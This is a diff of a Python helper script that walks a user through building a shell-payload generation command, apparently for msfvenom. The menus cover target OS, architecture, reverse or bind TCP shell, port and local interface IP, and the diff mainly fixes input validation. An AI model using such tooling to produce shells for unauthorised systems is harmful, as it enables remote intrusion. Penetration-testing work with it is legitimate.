@@ -41,8 +41,13 @@ def user_choice(options, prompt):
             max_num = options.stop
         try:
             user_input = int(input(prompt))
-            # The initial choice completes the `-p <payload>` portion of the command.
-            return user_input
+            
+            if user_input <= max_num and user_input > 0:
+                if type(options) == range: return user_input
+                else: return user_input - 1
+            else:
+                raise ValueError("User input out of range")
+
         except Exception:
             # Keep prompting until the user enters a valid menu number.
             print(f"Input not ok! Try entering a number from 1-{max_num}")
@@ -85,23 +90,22 @@ def get_ip(interface):
 
 # Step 1: Choose target operating system.
 options = ["linux", "windows"]
-command = f'{command} {user_choice(options, "Enter your choice: ")}/'
-print(command)
-sys.exit()
+choice = options[user_choice(options, "Enter your choice: ")]
+command = f'{command} {choice}/'
 
 # Step 2: Choose target architecture.
 options = ["x64", "x86"]
-command = user_choice(options, "Enter your choice: ")
+choice = options[user_choice(options, "Enter your choice: ")]
+command = f'{command}{choice}/'
 
 # Step 3: Choose payload type.
 options = ["shell_reverse_tcp", "shell_bind_tcp"]
-command = user_choice(options, "Enter your choice: ")
+choice = options[user_choice(options, "Enter your choice: ")]
+command = f'{command}{choice}'
 
 # Step 4: Choose the local/remote port used by the payload.
 options = range(1,65535)
 port = user_choice(options, "Enter your desired port: ")
-print(port)
-sys.exit()
 
 # Step 5: List available network interfaces and let the user pick one with an IPv4 address.
 interfaces = os.listdir("/sys/class/net/")
